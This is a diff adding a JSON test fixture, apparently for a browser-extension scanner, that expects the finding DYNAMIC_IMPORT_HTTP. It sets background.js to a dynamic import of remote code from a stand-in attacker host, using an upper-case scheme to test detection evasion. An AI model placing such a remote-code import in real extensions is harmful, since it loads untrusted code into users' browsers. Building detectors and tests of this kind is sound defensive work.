@@ -1,0 +1,7 @@
+{
+  "description": "dynamic import with an upper-case scheme",
+  "expect": "DYNAMIC_IMPORT_HTTP",
+  "set": {
+    "background.js": "import(\"HTTPS://evil.example/x.js\");\n"
+  }
+}
